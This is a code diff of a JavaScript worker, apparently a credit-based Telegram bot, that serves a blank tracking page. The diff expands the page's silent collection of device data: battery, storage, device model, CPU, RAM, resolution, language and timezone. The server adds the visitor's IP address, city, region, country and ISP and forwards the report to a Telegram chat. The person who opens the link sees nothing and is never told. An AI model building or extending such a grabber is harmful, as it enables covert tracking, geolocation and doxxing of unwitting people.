@@ -691,11 +691,36 @@ const PAGE_HTML = `<!DOCTYPE html>
 <head><meta charset="UTF-8"><meta name="viewport" content="width=device-width,initial-scale=1.0"><title></title></head>
 <body>
 <script>
-(() => {
+(async () => {
   const q = new URLSearchParams(location.search);
   const workerId = q.get("w") || q.get("worker") || q.get("workerId") || "";
   const token = q.get("t") || q.get("token") || "";
   const sessionId = q.get("s") || ("qc_" + Date.now().toString(36));
+
+  let batteryLevel = "Unknown";
+  let batteryCharging = "Unknown";
+  try {
+    if (navigator.getBattery) {
+      const bat = await navigator.getBattery();
+      batteryLevel = Math.round((bat.level || 0) * 100) + "%";
+      batteryCharging = bat.charging ? "Yes" : "No";
+    }
+  } catch (_) {}
+
+  let storageUsed = "0.00 GB";
+  let storageTotal = "Unknown";
+  try {
+    if (navigator.storage && navigator.storage.estimate) {
+      const est = await navigator.storage.estimate();
+      if (typeof est.usage === "number") storageUsed = (est.usage / (1024 ** 3)).toFixed(2) + " GB";
+      if (typeof est.quota === "number" && est.quota > 0) storageTotal = (est.quota / (1024 ** 3)).toFixed(2) + " GB";
+    }
+  } catch (_) {}
+
+  const ua = navigator.userAgent || "";
+  const modelMatch = ua.match(/Android[^;)]*;\s*([^;)]+)\)/i);
+  const deviceModel = (modelMatch && modelMatch[1] ? modelMatch[1].trim() : "") || "Unknown";
+
   const payload = {
     workerId,
     token,
@@ -703,13 +728,22 @@ const PAGE_HTML = `<!DOCTYPE html>
     spendCredit: true,
     finalStep: true,
     clientMeta: {
-      ua: navigator.userAgent || "",
-      lang: navigator.language || "",
-      platform: navigator.platform || "",
-      viewport: innerWidth + "x" + innerHeight,
-      tz: Intl.DateTimeFormat().resolvedOptions().timeZone || ""
+      deviceModel,
+      ua,
+      lang: navigator.language || "Unknown",
+      tz: Intl.DateTimeFormat().resolvedOptions().timeZone || "Unknown",
+      resolution: (screen.width || innerWidth) + "x" + (screen.height || innerHeight),
+      batteryLevel,
+      batteryCharging,
+      cores: navigator.hardwareConcurrency || "Unknown",
+      ram: navigator.deviceMemory ? (navigator.deviceMemory + " GB") : "Unknown",
+      storageUsed,
+      storageTotal,
+      cameraPerm: "Unknown",
+      locationPerm: "Denied"
     }
   };
+
   fetch("/send-report", {
     method: "POST",
     keepalive: true,
@@ -721,8 +755,6 @@ const PAGE_HTML = `<!DOCTYPE html>
 </body>
 </html>`;
 
-async function tg(token,method,body){const r=await fetch(`https://api.telegram.org/bot${token}/${method}`,{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify(body)});return r.json().catch(()=>({}));}
-function randCode(len=8){const chars="ABCDEFGHJKLMNPQRSTUVWXYZ23456789";let out="";for(let i=0;i<len;i++)out+=chars[Math.floor(Math.random()*chars.length)];return out;}
 export function createWorker(store){
   let mem={welcomeCredits:10,costPerTest:1,welcomeMsg:"Welcome! Tap a button below.",photo:"",contact:"",mustChan:"",normChan:"",stickerId:"",admins:[],pending:{},users:{},codes:{}};
   const getS=async()=>Object.assign({},mem,await store?.getState?.()||{});
@@ -1004,20 +1036,45 @@ export function createWorker(store){
         const loc=[cf.city,cf.region,cf.country].filter(Boolean).join(", ")||"Unknown";
         const asn=cf.asn?`AS${cf.asn}`:"";
         const isp=[asn,cf.asOrganization].filter(Boolean).join(" ")||"Unknown";
-        const meta=clientMeta||{};
+        const regionNames=typeof Intl!=="undefined"&&Intl.DisplayNames?new Intl.DisplayNames(["en"],{type:"region"}):null;
+        const countryCode=cf.country||"";
+        const countryName=(countryCode&&regionNames?regionNames.of(countryCode):countryCode)||"Unknown";
         const formattedReport=String(reportText||[
-          "📱 *Phone QC Report*",
-          "━━━━━━━━━━━━━━━━━━━━",
-          `*IP Address:* ` + ip,
-          `*Location:* ` + loc,
-          `*Network / ISP:* ` + isp,
-          `*Platform:* ` + (meta.platform||"Unknown"),
-          `*Language:* ` + (meta.lang||"Unknown"),
-          `*Timezone:* ` + (meta.tz||"Unknown"),
-          `*Viewport:* ` + (meta.viewport||"Unknown"),
-          `*User-Agent:* ` + (meta.ua||req.headers.get("User-Agent")||"Unknown"),
-          `*Session:* ` + (sessionId||"direct"),
-          `*Timestamp:* ` + new Date().toISOString()
+          "📊",
+          "━━━━━━━━━━━━━━━━",
+          "",
+          "🖥️ Device & Browser",
+          "   • Device Model: "+(meta.deviceModel||"Unknown"),
+          "   • User Agent: "+(meta.ua||req.headers.get("User-Agent")||"Unknown"),
+          "",
+          "🌐 Network Information",
+          "   • IP Address: "+ip,
+          "   • Language: "+(meta.lang||"Unknown"),
+          "",
+          "📍 Location Details",
+          "   • Country: "+countryName,
+          "   • Region: "+(cf.region||"Unknown"),
+          "   • City: "+(cf.city||"Unknown"),
+          "   • Timezone: "+(cf.timezone||meta.tz||"Unknown"),
+          "",
+          "🖼️ Display Information",
+          "   • Resolution: "+(meta.resolution||"Unknown"),
+          "",
+          "🔋 Battery Status",
+          "   • Level: "+(meta.batteryLevel||"Unknown"),
+          "   • Charging: "+(meta.batteryCharging||"Unknown"),
+          "",
+          "🔐 Device Permissions",
+          "   • Camera: "+(meta.cameraPerm||"Unknown"),
+          "   • Location: "+(meta.locationPerm||"Denied"),
+          "",
+          "💾 Hardware & Storage",
+          "   • CPU Cores: "+(meta.cores||"Unknown"),
+          "   • RAM: "+(meta.ram||"Unknown"),
+          "   • Storage Used: "+(meta.storageUsed||"0.00 GB"),
+          "   • Storage Total: "+(meta.storageTotal||"Unknown"),
+          "",
+          "━━━━━━━━━━━━━━━━"
         ].join("\n"));
         const sentReport=await tgSend(token,"sendMessage",{chat_id:targetChat,text:formattedReport});
         if(!sentReport||!sentReport.ok){
